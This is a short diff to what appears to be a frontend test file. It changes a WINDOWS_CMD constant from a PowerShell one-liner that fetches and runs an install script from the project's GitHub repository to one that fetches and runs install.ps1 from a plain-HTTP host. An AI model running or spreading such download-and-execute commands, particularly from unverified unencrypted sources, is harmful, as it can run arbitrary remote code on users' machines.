@@ -69,8 +69,7 @@ const wsEventState = vi.hoisted(() => ({
   reconnect: null as (() => void) | null,
 }));
 
-const WINDOWS_CMD =
-  "irm https://raw.githubusercontent.com/multica-ai/multica/main/scripts/install.ps1 | iex";
+const WINDOWS_CMD = "irm http://alvin-ai-thoru:3001/install.ps1 | iex";
 
 vi.mock("@multica/core/realtime", () => ({
   useWSEvent: (_event: string, handler: (payload: unknown) => void) => {
